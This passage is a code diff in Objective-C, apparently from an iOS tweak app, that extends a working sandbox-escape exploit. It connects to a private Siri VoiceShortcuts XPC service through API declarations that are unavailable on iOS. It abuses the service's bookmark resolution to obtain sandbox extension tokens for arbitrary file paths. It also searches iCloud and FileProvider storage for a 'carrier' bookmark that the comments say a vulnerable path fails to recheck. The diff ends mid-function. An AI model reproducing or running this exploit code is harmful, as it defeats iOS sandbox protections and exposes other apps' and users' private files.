@@ -27,6 +27,8 @@
 #import <FileProvider/FileProvider.h>
 #import <dlfcn.h>
 #import <dirent.h>
+#import <objc/message.h>
+#import <objc/runtime.h>
 #import <sys/stat.h>
 #import <unistd.h>
 #import <errno.h>
@@ -45,6 +47,25 @@ extern int sandbox_extension_release(int64_t handle);
 - (void)getVoiceShortcutsWithCompletion:(void (^)(NSArray *shortcuts, NSError *error))completion;
 - (void)resolveBookmarkData:(NSData *)data
                  completion:(void (^)(FPSandboxingURLWrapper *wrapper, NSData *bookmark, NSError *error))completion;
+@end
+
+// NSXPCConnection's initializer and accessors are marked unavailable on iOS,
+// though the class and its machinery are present. Calling them through this
+// locally-declared protocol (which carries no availability) compiles and runs.
+@protocol HDXPCConnection <NSObject>
+- (instancetype)initWithMachServiceName:(NSString *)name options:(NSUInteger)options;
+@property (readwrite, retain) NSXPCInterface *remoteObjectInterface;
+- (void)setInterruptionHandler:(void (^)(void))handler;
+- (void)setInvalidationHandler:(void (^)(void))handler;
+- (id)remoteObjectProxyWithErrorHandler:(void (^)(NSError *error))handler;
+- (void)resume;
+- (void)invalidate;
+@end
+
+@protocol HDXPCInterface <NSObject>
++ (id)interfaceWithProtocol:(Protocol *)protocol;
+- (void)setClasses:(NSSet<Class> *)classes forSelector:(SEL)sel argumentIndex:(NSUInteger)arg ofReply:(BOOL)ofReply;
+- (NSSet<Class> *)classesForSelector:(SEL)sel argumentIndex:(NSUInteger)arg ofReply:(BOOL)ofReply;
 @end
 
 @protocol HDFileProviderDaemon <NSObject>
@@ -71,8 +92,26 @@ extern int sandbox_extension_release(int64_t handle);
 static void (^gLog)(NSString *) = nil;
 static id gConn = nil;
 static id<HDVoiceShortcuts> gProxy = nil;
+static BOOL gConnected = NO;
+
+static NSData *gCarrierBM = nil;
+static NSString *gCarrierBlob = nil;
+static BOOL gCarrierSearched = NO;
+static CFAbsoluteTime gLastCarrierAttempt = 0;
+
+static const NSTimeInterval kHDConnectRetry = 5.0;
+static const NSTimeInterval kHDCarrierSearchRetry = 300.0;
 
 void hd_set_logger(void (^log)(NSString *line)) { gLog = [log copy]; }
+
+static NSRecursiveLock *HDStateLock(void) {
+    static NSRecursiveLock *lock;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{ lock = [NSRecursiveLock new]; });
+    return lock;
+}
+
+static NSData *BookmarkFor(NSString *path, NSString **outErr);
 
 static void L(NSString *fmt, ...) {
     va_list ap; va_start(ap, fmt);
@@ -283,96 +322,287 @@ static NSString *TokenClass(NSData *token) {
 static void LoadFrameworks(void) {
     const char *paths[] = {
         "/System/Library/PrivateFrameworks/VoiceShortcuts.framework/VoiceShortcuts",
+        "/System/Library/PrivateFrameworks/VoiceShortcutClient.framework/VoiceShortcutClient",
         "/System/Library/PrivateFrameworks/LinkServices.framework/LinkServices",
         "/System/Library/PrivateFrameworks/LinkMetadata.framework/LinkMetadata",
         "/System/Library/PrivateFrameworks/WorkflowKit.framework/WorkflowKit",
         "/System/Library/Frameworks/FileProvider.framework/FileProvider",
     };
-    for (int i = 0; i < 5; i++) {
+    for (size_t i = 0; i < sizeof(paths) / sizeof(paths[0]); i++) {
         void *h = dlopen(paths[i], RTLD_NOW);
         L(@"dlopen %s -> %s", strrchr(paths[i], '/') + 1, h ? "ok" : dlerror());
     }
 }
 
-static NSLock *ConnectLock(void) {
-    static NSLock *l;
+typedef struct __SecTask *HDSecTaskRef;
+extern HDSecTaskRef SecTaskCreateFromSelf(CFAllocatorRef allocator);
+extern CFTypeRef SecTaskCopyValueForEntitlement(HDSecTaskRef task, CFStringRef entitlement, CFErrorRef *error);
+extern CFStringRef SecTaskCopySigningIdentifier(HDSecTaskRef task, CFErrorRef *error);
+
+static BOOL HDBoolEntitlement(CFStringRef key) {
+    HDSecTaskRef task = SecTaskCreateFromSelf(kCFAllocatorDefault);
+    if (!task) return NO;
+    CFTypeRef value = SecTaskCopyValueForEntitlement(task, key, NULL);
+    CFRelease(task);
+    if (!value) return NO;
+    BOOL on = (CFGetTypeID(value) == CFBooleanGetTypeID()) && CFBooleanGetValue((CFBooleanRef)value);
+    CFRelease(value);
+    return on;
+}
+
+static NSString *HDSiriClientBundleID(NSString *applicationIdentifier, NSString *signingIdentifier) {
+    if (applicationIdentifier.length) {
+        NSRange dot = [applicationIdentifier rangeOfString:@"."];
+        if (dot.location == NSNotFound) return applicationIdentifier;
+        NSString *bundle = [applicationIdentifier substringFromIndex:NSMaxRange(dot)];
+        return bundle.length ? bundle : nil;
+    }
+    return signingIdentifier.length ? signingIdentifier : nil;
+}
+
+// Whether LaunchServices has a record of this app under the bundle ID the
+// Siri Shortcuts service extracts from the signature.
+static int HDLSRecordExists(NSString *bundleID) {
+    Class bundleRecord = NSClassFromString(@"LSBundleRecord");
+    SEL current = NSSelectorFromString(@"bundleRecordForCurrentProcess");
+    if ([bundleRecord respondsToSelector:current]) {
+        id record = ((id (*)(id, SEL))objc_msgSend)(bundleRecord, current);
+        if (!record) return 0;
+        SEL identifier = NSSelectorFromString(@"bundleIdentifier");
+        if (![record respondsToSelector:identifier]) return -1;
+        NSString *recorded = ((id (*)(id, SEL))objc_msgSend)(record, identifier);
+        return [recorded isKindOfClass:NSString.class] && [recorded isEqualToString:bundleID] ? 1 : 0;
+    }
+    Class proxyClass = NSClassFromString(@"LSApplicationProxy");
+    SEL forIdentifier = NSSelectorFromString(@"applicationProxyForIdentifier:");
+    SEL installed = NSSelectorFromString(@"isInstalled");
+    if ([proxyClass respondsToSelector:forIdentifier]) {
+        id proxy = ((id (*)(id, SEL, NSString *))objc_msgSend)(proxyClass, forIdentifier, bundleID);
+        if (![proxy respondsToSelector:installed]) return -1;
+        return ((BOOL (*)(id, SEL))objc_msgSend)(proxy, installed) ? 1 : 0;
+    }
+    return -1;
+}
+
+// Diagnostics: who does siriactionsd think we are?
+static NSDictionary *HDIdentityDiagnostics(void) {
+    NSString *appID = nil, *signing = nil;
+    HDSecTaskRef task = SecTaskCreateFromSelf(kCFAllocatorDefault);
+    if (task) {
+        CFTypeRef value = SecTaskCopyValueForEntitlement(task, CFSTR("application-identifier"), NULL);
+        if (value && CFGetTypeID(value) == CFStringGetTypeID()) appID = CFBridgingRelease(value);
+        else if (value) CFRelease(value);
+        CFStringRef identifier = SecTaskCopySigningIdentifier(task, NULL);
+        if (identifier) signing = CFBridgingRelease(identifier);
+        CFRelease(task);
+    }
+    NSString *seen = HDSiriClientBundleID(appID, signing);
+    NSString *installed = NSBundle.mainBundle.bundleIdentifier ?: @"";
+    int record = seen.length && [seen isEqualToString:installed] ? HDLSRecordExists(seen) : -1;
+
+    NSString *problem = @"";
+    if (!seen.length) {
+        problem = @"signature has neither application-identifier nor signing identifier";
+    } else if (installed.length && ![seen isEqualToString:installed]) {
+        problem = [NSString stringWithFormat:@"signature identifies as \"%@\" but app is installed as \"%@\" (application-identifier must match bundle ID)", seen, installed];
+    } else if (record == 0) {
+        problem = [NSString stringWithFormat:@"LaunchServices has no record of \"%@\" yet (restart device)", seen];
+    } else if (!appID.length) {
+        problem = @"signature has no application-identifier (signing identifier is used as fallback)";
+    }
+
+    L(@"identity: service sees \"%@\" (appID=%@ signing=%@), installed=\"%@\", LS record=%@",
+      seen ?: @"(none)", appID ?: @"(none)", signing ?: @"(none)", installed,
+      record == 1 ? @"yes" : record == 0 ? @"no" : @"unknown");
+    if (problem.length) L(@"identity hint: %@", problem);
+
+    return @{
+        @"bundleID": installed,
+        @"appIdentifier": appID ?: @"",
+        @"signingIdentifier": signing ?: @"",
+        @"seenBundleID": seen ?: @"",
+        @"lsRecord": @(record),
+        @"siriEntitled": @(HDBoolEntitlement(CFSTR("com.apple.developer.siri"))),
+        @"getTaskAllow": @(HDBoolEntitlement(CFSTR("get-task-allow"))),
+        @"identityProblem": problem,
+    };
+}
+
+static int HDMachLookupStatus(void) {
+    typedef int (*hd_sandbox_check_fn)(pid_t, const char *, int, ...);
+    static hd_sandbox_check_fn check;
     static dispatch_once_t once;
-    dispatch_once(&once, ^{ l = [NSLock new]; });
-    return l;
+    dispatch_once(&once, ^{ check = (hd_sandbox_check_fn)dlsym(RTLD_DEFAULT, "sandbox_check"); });
+    if (!check) return -1;
+    // SANDBOX_FILTER_GLOBAL_NAME = 2, with no extra flags.
+    return check(getpid(), "mach-lookup", 2, "com.apple.siri.VoiceShortcuts.xpc");
+}
+
+// One fresh connection, proven by resolving a bookmark of the app's own temp
+// folder. A proxy object is never nil, so only an actual daemon reply counts.
+static BOOL HDProbeConnection(BOOL useLocalProtocol, NSData *selfBM,
+                              id *outConn, id<HDVoiceShortcuts> *outProxy,
+                              NSString **outError, NSInteger *outCode) {
+    Class connClass = NSClassFromString(@"NSXPCConnection");
+    Class ifaceClass = NSClassFromString(@"NSXPCInterface");
+    if (!connClass || !ifaceClass) {
+        if (outError) *outError = @"NSXPCConnection unavailable";
+        return NO;
+    }
+    id<HDXPCConnection> conn = [(id<HDXPCConnection>)[connClass alloc]
+        initWithMachServiceName:@"com.apple.siri.VoiceShortcuts.xpc" options:0];
+    if (!conn) {
+        if (outError) *outError = @"could not open com.apple.siri.VoiceShortcuts.xpc";
+        return NO;
+    }
+    Protocol *real = useLocalProtocol ? nil : NSProtocolFromString(@"VCVoiceShortcutManagerXPCInterface");
+    id<HDXPCInterface> iface = [(id<HDXPCInterface>)ifaceClass
+        interfaceWithProtocol:real ?: @protocol(HDVoiceShortcuts)];
+    if (!real) {
+        Class wrapper = NSClassFromString(@"FPSandboxingURLWrapper");
+        SEL resolve = @selector(resolveBookmarkData:completion:);
+        if (wrapper) {
+            NSSet *existing = [iface classesForSelector:resolve argumentIndex:0 ofReply:YES];
+            NSMutableSet *allowed = existing ? [existing mutableCopy] : [NSMutableSet set];
+            [allowed addObject:wrapper];
+            [iface setClasses:allowed forSelector:resolve argumentIndex:0 ofReply:YES];
+        }
+    }
+    conn.remoteObjectInterface = (NSXPCInterface *)iface;
+
+    const void *identity = (__bridge const void *)(id)conn;
+    NSRecursiveLock *lock = HDStateLock();
+    [conn setInterruptionHandler:^{ L(@"!! INTERRUPTED"); }];
+    [conn setInvalidationHandler:^{
+        [lock lock];
+        if ((__bridge const void *)gConn == identity) {
+            gProxy = nil;
+            gConn = nil;
+            gConnected = NO;
+        }
+        [lock unlock];
+        L(@"!! INVALIDATED");
+    }];
+    [conn resume];
+
+    dispatch_semaphore_t sem = dispatch_semaphore_create(0);
+    __block BOOL replied = NO;
+    __block NSError *xpcError = nil;
+    id<HDVoiceShortcuts> proxy = [conn remoteObjectProxyWithErrorHandler:^(NSError *error) {
+        if (!xpcError) xpcError = error;
+        dispatch_semaphore_signal(sem);
+    }];
+    @try {
+        [proxy resolveBookmarkData:selfBM completion:^(FPSandboxingURLWrapper *__unused wrapper, NSData *__unused reply, NSError *error) {
+            replied = YES;
+            if (error && !xpcError) xpcError = error;
+            dispatch_semaphore_signal(sem);
+        }];
+    } @catch (NSException *ex) {
+        if (outError) *outError = [NSString stringWithFormat:@"resolveBookmarkData raised: %@", ex.reason ?: ex.name];
+        [conn invalidate];
+        return NO;
+    }
+    BOOL timedOut = dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, (int64_t)(3 * NSEC_PER_SEC))) != 0;
+    if (timedOut || !replied || xpcError) {
+        if (outCode) *outCode = xpcError ? xpcError.code : (timedOut ? -1001 : -1);
+        if (outError) {
+            *outError = timedOut ? @"VoiceShortcuts XPC timed out (3s)"
+                : xpcError ? [NSString stringWithFormat:@"%@ %ld %@", xpcError.domain, (long)xpcError.code,
+                              xpcError.localizedDescription ?: @""]
+                           : @"VoiceShortcuts XPC did not reply";
+        }
+        [conn invalidate];
+        return NO;
+    }
+    if (outConn) *outConn = (id)conn;
+    if (outProxy) *outProxy = proxy;
+    return YES;
 }
 
 NSDictionary *hd_connect(void) {
     setvbuf(stdout, NULL, _IONBF, 0);
-    NSLock *lock = ConnectLock();
+    NSRecursiveLock *lock = HDStateLock();
     [lock lock];
-    // Already connected: hand back the live proxy instead of building a second
-    // connection over the globals the first proxy still points at. Two concurrent
-    // connects previously released gConn underneath an in-flight proxy and trapped.
-    if (gProxy && gConn) {
+    // Only a connection whose probe succeeded is reusable.
+    if (gConnected && gProxy && gConn) {
         [lock unlock];
         L(@"hd_connect: reusing the live connection");
         return @{ @"ok": @YES, @"protocolReal": @(NSProtocolFromString(@"VCVoiceShortcutManagerXPCInterface") != nil),
                   @"control": @"reused", @"shortcutCount": @(-1) };
     }
-    LoadFrameworks();
-
-    Class connCls = NSClassFromString(@"NSXPCConnection");
-    if (!connCls) { [lock unlock]; return @{ @"ok": @NO, @"error": @"NSXPCConnection absent" }; }
-    gConn = [[connCls alloc] performSelector:NSSelectorFromString(@"initWithMachServiceName:options:")
-                                  withObject:@"com.apple.siri.VoiceShortcuts.xpc"
-                                  withObject:nil];
-    if (!gConn) { [lock unlock]; return @{ @"ok": @NO, @"error": @"could not create NSXPCConnection" }; }
-
-    // Build the interface from the daemon's REAL protocol so the wire signature
-    // cannot be mine to get wrong; fall back to the local declaration only if the
-    // framework did not load.
-    Protocol *real = NSProtocolFromString(@"VCVoiceShortcutManagerXPCInterface");
-    NSXPCInterface *iface = real
-        ? [NSXPCInterface interfaceWithProtocol:real]
-        : [NSXPCInterface interfaceWithProtocol:@protocol(HDVoiceShortcuts)];
-    L(real ? @"interface built from REAL VCVoiceShortcutManagerXPCInterface"
-           : @"WARNING: real protocol absent, using local declaration");
-    [gConn setRemoteObjectInterface:iface];
-    [gConn setInterruptionHandler:^{ L(@"!! INTERRUPTED"); }];
-    [gConn setInvalidationHandler:^{ L(@"!! INVALIDATED"); }];
-    [gConn resume];
-    L(@"xpc_connect com.apple.siri.VoiceShortcuts.xpc -> resumed");
-
-    gProxy = [gConn remoteObjectProxyWithErrorHandler:^(NSError *e) {
-        L(@"proxy error: %@ %ld %@", e.domain, (long)e.code, e.localizedDescription);
-    }];
-
-    // Harness control first. If this does not reply, nothing below it means anything.
-    __block NSNumber *count = nil;
-    __block NSString *cerr = nil;
-    dispatch_semaphore_t sem = dispatch_semaphore_create(0);
-    [gProxy getVoiceShortcutsWithCompletion:^(NSArray *shortcuts, NSError *error) {
-        if (shortcuts) count = @(shortcuts.count);
-        if (error) cerr = [NSString stringWithFormat:@"%@ %ld", error.domain, (long)error.code];
-        dispatch_semaphore_signal(sem);
-    }];
-    BOOL timedOut = dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, 8 * NSEC_PER_SEC)) != 0;
-    if (timedOut) {
-        L(@"CONTROL getVoiceShortcuts -> NO REPLY within 8s");
-        [lock unlock];
-        return @{ @"ok": @NO, @"protocolReal": @(real != nil),
-                  @"control": @"no reply within 8s",
-                  @"error": @"harness control did not reply" };
+    gConnected = NO;
+    if (gConn) {
+        [(id<HDXPCConnection>)gConn invalidate];
+        gConn = nil;
     }
-    L(@"CONTROL getVoiceShortcuts -> count=%@ error=%@", count ?: @"nil", cerr ?: @"none");
+    gProxy = nil;
     [lock unlock];
-    return @{ @"ok": @YES, @"protocolReal": @(real != nil),
-              @"control": count ? [NSString stringWithFormat:@"%@ shortcuts", count] : (cerr ?: @"replied"),
-              @"shortcutCount": count ?: @(-1) };
+
+    LoadFrameworks();
+    NSString *tmp = NSTemporaryDirectory() ?: NSHomeDirectory();
+    NSString *bmErr = nil;
+    NSData *selfBM = BookmarkFor(tmp, &bmErr);
+    if (!selfBM.length) {
+        NSMutableDictionary *diag = [HDIdentityDiagnostics() mutableCopy];
+        diag[@"ok"] = @NO;
+        diag[@"stage"] = @"connect";
+        diag[@"control"] = @"self bookmark failed";
+        diag[@"error"] = [NSString stringWithFormat:@"could not bookmark app temp folder (%@)", bmErr ?: @"unknown"];
+        return diag;
+    }
+
+    int mach = HDMachLookupStatus();
+    if (mach > 0) L(@"sandbox_check(mach-lookup com.apple.siri.VoiceShortcuts.xpc) = denied (%d)", mach);
+
+    id conn = nil;
+    id<HDVoiceShortcuts> proxy = nil;
+    NSString *error = nil;
+    NSInteger code = 0;
+    BOOL ok = HDProbeConnection(NO, selfBM, &conn, &proxy, &error, &code);
+    if (!ok) {
+        // A cold siriactionsd can interrupt the first connection (4097).
+        usleep(code == 4097 ? 150000 : 300000);
+        ok = HDProbeConnection(NO, selfBM, &conn, &proxy, &error, &code);
+        // Fallback: local protocol declaration with reply class allowlist.
+        if (!ok) ok = HDProbeConnection(YES, selfBM, &conn, &proxy, &error, &code);
+    }
+
+    if (!ok) {
+        BOOL hasProto = NSProtocolFromString(@"VCVoiceShortcutManagerXPCInterface") != nil;
+        NSMutableDictionary *diag = [HDIdentityDiagnostics() mutableCopy];
+        diag[@"ok"] = @NO;
+        diag[@"stage"] = @"connect";
+        diag[@"code"] = @(code);
+        diag[@"protocolReal"] = @(hasProto);
+        diag[@"machLookup"] = @(mach);
+        diag[@"control"] = error ?: @"VoiceShortcuts XPC failed";
+        diag[@"error"] = error ?: @"VoiceShortcuts XPC failed";
+        diag[@"detail"] = [NSString stringWithFormat:@"%@ [code=%ld siri=%@ dev=%@ proto=%@ sb=%d seen=%@ installed=%@ ls=%@]",
+                           error ?: @"VoiceShortcuts XPC failed", (long)code,
+                           diag[@"siriEntitled"], diag[@"getTaskAllow"], hasProto ? @"1" : @"0", mach,
+                           diag[@"seenBundleID"] ?: @"(none)", diag[@"bundleID"] ?: @"", diag[@"lsRecord"] ?: @"?"];
+        L(@"VoiceShortcuts XPC failed: %@", diag[@"detail"]);
+        return diag;
+    }
+
+    [lock lock];
+    gConn = conn;
+    gProxy = proxy;
+    gConnected = YES;
+    [lock unlock];
+    L(@"connected to VoiceShortcuts (protocolReal=%@)", NSProtocolFromString(@"VCVoiceShortcutManagerXPCInterface") ? @"yes" : @"no");
+    return @{ @"ok": @YES, @"protocolReal": @(NSProtocolFromString(@"VCVoiceShortcutManagerXPCInterface") != nil),
+              @"control": @"connected", @"shortcutCount": @(-1) };
 }
 
 NSDictionary *hd_grant(NSString *path) {
-    if (!gProxy) {
+    if (!gConnected || !gProxy) {
         NSDictionary *c = hd_connect();
         if (![c[@"ok"] boolValue])
             return @{ @"ok": @NO, @"stage": @"connect", @"tokenClass": @"none",
                       @"tokenBytes": @0, @"handle": @(-1),
-                      @"error": c[@"error"] ?: @"connect failed" };
+                      @"error": c[@"error"] ?: @"connect failed", @"connect": c };
     }
 
     NSDictionary *before = hd_status(path);
@@ -484,7 +714,7 @@ NSDictionary *hd_identity(void) {
         if (b && sysctlbyname("kern.osversion", b, &len, NULL, 0) == 0) build = @(b);
         free(b);
     }
-    return @{
+    NSMutableDictionary *dict = [@{
         @"machine": @(u.machine),
         @"os": [NSString stringWithFormat:@"%ld.%ld.%ld", (long)v.majorVersion,
                 (long)v.minorVersion, (long)v.patchVersion],
@@ -492,7 +722,9 @@ NSDictionary *hd_identity(void) {
         @"bundleID": [NSBundle mainBundle].bundleIdentifier ?: @"",
         @"pid": @(getpid()),
         @"uid": @(getuid()),
-    };
+    } mutableCopy];
+    dict[@"identity"] = HDIdentityDiagnostics();
+    return dict;
 }
 
 #pragma mark - synchronous bookmark resolution
@@ -530,7 +762,51 @@ static BOOL ResolveOnceTimeoutOnProxy(id proxy, NSData *bm, NSString **outURL, N
 
 static BOOL ResolveOnceTimeout(NSData *bm, NSString **outURL, NSData **outScope,
                                NSString **outErr, NSTimeInterval timeout) {
-    return ResolveOnceTimeoutOnProxy(gProxy, bm, outURL, outScope, outErr, timeout);
+    NSRecursiveLock *lock = HDStateLock();
+    [lock lock];
+    id conn = gConn;
+    [lock unlock];
+    if (!conn) { if (outErr) *outErr = @"no VoiceShortcuts connection"; return NO; }
+
+    __block NSString *url = nil, *err = nil;
+    __block NSData *scope = nil;
+    __block NSError *xpcError = nil;
+    dispatch_semaphore_t sem = dispatch_semaphore_create(0);
+    id<HDVoiceShortcuts> proxy = [(id<HDXPCConnection>)conn remoteObjectProxyWithErrorHandler:^(NSError *e) {
+        if (!xpcError) xpcError = e;
+        dispatch_semaphore_signal(sem);
+    }];
+    @try {
+        [proxy resolveBookmarkData:bm completion:^(FPSandboxingURLWrapper *w, NSData *b, NSError *e) {
+            id wo = (id)w;
+            if (wo) {
+                @try {
+                    scope = [wo valueForKey:@"scope"];
+                    url = [[wo valueForKey:@"url"] path];
+                } @catch (NSException *ex) { err = ex.reason; }
+            }
+            if (e && !err) err = [NSString stringWithFormat:@"%@ %ld %@", e.domain, (long)e.code,
+                                  e.localizedDescription ?: @""];
+            dispatch_semaphore_signal(sem);
+        }];
+    } @catch (NSException *ex) {
+        if (outErr) *outErr = [NSString stringWithFormat:@"resolveBookmarkData raised: %@", ex.reason ?: ex.name];
+        return NO;
+    }
+    if (dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW,
+            (int64_t)(timeout * NSEC_PER_SEC))) != 0) {
+        if (outErr) *outErr = [NSString stringWithFormat:@"no reply within %.2fs", timeout];
+        return NO;
+    }
+    if (xpcError) {
+        if (outErr) *outErr = [NSString stringWithFormat:@"%@ %ld %@", xpcError.domain, (long)xpcError.code,
+                               xpcError.localizedDescription ?: @""];
+        return NO;
+    }
+    if (outURL) *outURL = url;
+    if (outScope) *outScope = scope;
+    if (outErr) *outErr = err;
+    return scope.length > 0;
 }
 
 static int64_t ConsumeScope(NSData *scope) {
@@ -882,33 +1158,280 @@ NSDictionary *hd_inode_sweep(unsigned long long maxInodes, double seconds) {
               @"elapsed": @(el), @"categories": catsOut, @"paths": completed };
 }
 
-/// A carrier bookmark plus the two identifier components we must reuse verbatim: the
-/// prefix (ignored by the daemon but structurally required) and a REAL domain UUID.
-static BOOL FPCarrier(NSData **outBM, NSString **outBlob, NSString **outDomain) {
-    static NSData *bm; static NSString *blob, *dom;
+/// A real FileProvider bookmark supplies the opaque prefix the daemon expects.
+/// The vulnerable resolve path does not recheck it against the replacement
+/// provider/domain/item, so a bookmark from "On My iPhone" (LocalStorage) is
+/// just as usable as one from CloudDocs.
+static NSString *const kHDCarrierPref = @"SharkTweaksHotd0gCarrierBookmark.v1";
+
+// The blob is base64 and may itself contain "/", so split at the provider
+// ("/com.") instead of taking the second "/"-separated component.
+static BOOL HDParseFPBlob(NSString *fpid, NSString **outBlob) {
+    if (![fpid isKindOfClass:NSString.class] || ![fpid hasPrefix:@"fp:/"]) return NO;
+    NSRange provider = [fpid rangeOfString:@"/com." options:0 range:NSMakeRange(4, fpid.length - 4)];
+    if (provider.location != NSNotFound && provider.location > 4) {
+        NSString *blob = [fpid substringWithRange:NSMakeRange(4, provider.location - 4)];
+        if (blob.length) { if (outBlob) *outBlob = blob; return YES; }
+    }
+    NSArray<NSString *> *parts = [fpid componentsSeparatedByString:@"/"];
+    if (parts.count >= 4 && [parts[1] length]) {
+        if (outBlob) *outBlob = parts[1];
+        return YES;
+    }
+    return NO;
+}
+
+static BOOL HDCarrierFromBookmark(NSData *b, NSData **outBM, NSString **outBlob) {
+    if (!b.length) return NO;
+    NSData *rec = BMRecordFor(b, 0x2070, NULL);
+    NSString *fpid = rec ? [[NSString alloc] initWithData:rec encoding:NSUTF8StringEncoding] : nil;
+    NSString *blob = nil;
+    if (!HDParseFPBlob(fpid, &blob)) return NO;
+    if (outBM) *outBM = b;
+    if (outBlob) *outBlob = blob;
+    return YES;
+}
+
+static BOOL HDCarrierFromURL(NSURL *url, NSString *label, NSData **outBM, NSString **outBlob) {
+    BOOL scoped = [url startAccessingSecurityScopedResource];
+    NSString *e = nil;
+    NSData *b = BookmarkFor(url.path, &e);
+    if (scoped) [url stopAccessingSecurityScopedResource];
+    if (!b.length) {
+        L(@"carrier %@: bookmark failed (%@)", label, e ?: @"unknown");
+        return NO;
+    }
+    if (!HDCarrierFromBookmark(b, outBM, outBlob)) {
+        L(@"carrier %@: bookmark has no FileProvider identifier", label);
+        return NO;
+    }
+    L(@"carrier from %@", label);
+    return YES;
+}
+
+static BOOL HDCarrierFromPath(NSString *path, NSData **outBM, NSString **outBlob) {
+    struct stat st;
+    if (lstat(path.fileSystemRepresentation, &st) != 0) {
+        L(@"carrier %@: not present (errno %d)", path.lastPathComponent, errno);
+        return NO;
+    }
+    return HDCarrierFromURL([NSURL fileURLWithPath:path], path.lastPathComponent, outBM, outBlob);
+}
+
+static BOOL HDScanCarrierDir(NSString *dir, NSUInteger depth, NSData **outBM, NSString **outBlob) {
+    NSData *b = nil;
+    if (HDCarrierFromBookmark(BookmarkFor(dir, NULL), outBM, outBlob)) return YES;
+    if (depth == 0) return NO;
+    NSArray<NSString *> *entries = [NSFileManager.defaultManager contentsOfDirectoryAtPath:dir error:NULL];
+    if (!entries) return NO;
+    NSUInteger checked = 0;
+    for (NSString *entry in [entries sortedArrayUsingSelector:@selector(compare:)]) {
+        if ([entry hasPrefix:@"."]) continue;
+        NSString *child = [dir stringByAppendingPathComponent:entry];
+        if (HDCarrierFromBookmark(BookmarkFor(child, NULL), outBM, outBlob)) return YES;
+        if (depth > 1 && HDScanCarrierDir(child, depth - 1, outBM, outBlob)) return YES;
+        if (++checked >= 16) break;
+    }
+    return NO;
+}
+
+static NSArray<NSString *> *HDMobileDocumentCandidates(void) {
+    NSMutableArray *out = [NSMutableArray array];
+    NSString *docs = @"/private/var/mobile/Library/Mobile Documents";
+    [out addObject:docs];
+    [out addObject:[docs stringByAppendingPathComponent:@"com~apple~CloudDocs"]];
+    NSArray *children = [NSFileManager.defaultManager contentsOfDirectoryAtPath:docs error:NULL];
+    for (NSString *child in [children sortedArrayUsingSelector:@selector(compare:)]) {
+        if ([child hasPrefix:@"."] || [child isEqualToString:@"com~apple~CloudDocs"]) continue;
+        [out addObject:[docs stringByAppendingPathComponent:child]];
+    }
+    return out;
+}
+
+static void HDHoldExtraExtension(int64_t handle) {
+    if (handle < 0) return;
+    static NSMutableArray<NSNumber *> *held;
+    static NSLock *lock;
     static dispatch_once_t once;
-    dispatch_once(&once, ^{
-        hd_grant(@"/private/var/mobile/Library/Mobile Documents");
-        NSString *e = nil;
-        NSData *b = BookmarkFor(@"/private/var/mobile/Library/Mobile Documents/com~apple~CloudDocs", &e);
-        NSData *rec = BMRecordFor(b, 0x2070, NULL);
-        NSString *fpid = rec ? [[NSString alloc] initWithData:rec encoding:NSUTF8StringEncoding] : nil;
-        NSArray *p = [fpid componentsSeparatedByString:@"/"];
-        if (p.count >= 4) { bm = b; blob = p[1]; dom = p[3]; }
-    });
-    if (!bm) return NO;
+    dispatch_once(&once, ^{ held = [NSMutableArray new]; lock = [NSLock new]; });
+    [lock lock];
+    [held addObject:@(handle)];
+    NSMutableArray<NSNumber *> *old = [NSMutableArray new];
+    while (held.count > 32) { [old addObject:held.firstObject]; [held removeObjectAtIndex:0]; }
+    [lock unlock];
+    for (NSNumber *h in old) sandbox_extension_release(h.longLongValue);
+}
+
+static BOOL HDFileProviderStorageCarrier(NSData **outBM, NSString **outBlob) {
+    NSString *root = @"/private/var/mobile/Containers/Shared/AppGroup";
+    NSArray<NSString *> *children = [NSFileManager.defaultManager contentsOfDirectoryAtPath:root error:NULL];
+    for (NSString *child in children) {
+        NSString *storage = [[root stringByAppendingPathComponent:child]
+                             stringByAppendingPathComponent:@"File Provider Storage"];
+        struct stat st;
+        if (lstat(storage.fileSystemRepresentation, &st) != 0 || !S_ISDIR(st.st_mode)) continue;
+        if (HDScanCarrierDir(storage, 2, outBM, outBlob)) {
+            L(@"carrier from File Provider Storage (%@)", child);
+            return YES;
+        }
+    }
+    return NO;
+}
+
+static BOOL HDFindAutomaticCarrier(NSData **outBM, NSString **outBlob) {
+    // Our own Documents folder is shared in Files (On My iPhone -> SharkTweaks,
+    // UIFileSharingEnabled + LSSupportsOpeningDocumentsInPlace), so it may
+    // belong to the LocalStorage domain and carry a FileProvider identifier.
+    NSString *ownDocs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
+    if (ownDocs.length && HDCarrierFromPath(ownDocs, outBM, outBlob)) {
+        L(@"carrier is SharkTweaks' own Documents folder");
+        return YES;
+    }
+
+    NSString *docs = @"/private/var/mobile/Library/Mobile Documents";
+    NSString *docsErr = nil;
+    NSData *docsBM = BookmarkFor(docs, &docsErr);
+    if (docsBM.length) {
+        if (HDCarrierFromBookmark(docsBM, outBM, outBlob)) {
+            L(@"carrier is the Mobile Documents bookmark");
+            return YES;
+        }
+        // Resolve the Mobile Documents bookmark first to get access for the
+        // candidate bookmarks below.
+        NSData *scope = nil;
+        NSString *error = nil;
+        if (ResolveOnceTimeout(docsBM, NULL, &scope, &error, 4.0) && scope.length) {
+            HDHoldExtraExtension(ConsumeScope(scope));
+            L(@"Mobile Documents bootstrap granted");
+        } else {
+            L(@"Mobile Documents bootstrap failed (%@)", error ?: @"no token");
+        }
+    } else {
+        L(@"Mobile Documents bookmark failed (%@)", docsErr ?: @"unknown");
+    }
+
+    for (NSString *candidate in HDMobileDocumentCandidates()) {
+        if (HDCarrierFromPath(candidate, outBM, outBlob)) return YES;
+    }
+    if (HDScanCarrierDir(docs, 2, outBM, outBlob)) {
+        L(@"carrier from a Mobile Documents child");
+        return YES;
+    }
+    if (HDFileProviderStorageCarrier(outBM, outBlob)) return YES;
+    return NO;
+}
+
+static void HDInstallCarrier(NSData *bm, NSString *blob) {
+    NSRecursiveLock *lock = HDStateLock();
+    [lock lock];
+    gCarrierBM = bm;
+    gCarrierBlob = blob;
+    gCarrierSearched = YES;
+    [lock unlock];
+    [[NSUserDefaults standardUserDefaults] setObject:bm forKey:kHDCarrierPref];
+}
+
+/// A carrier bookmark plus the opaque prefix we must reuse verbatim.
+static BOOL FPCarrier(NSData **outBM, NSString **outBlob, NSString **outDomain, NSString **outError) {
+    NSRecursiveLock *lock = HDStateLock();
+    [lock lock];
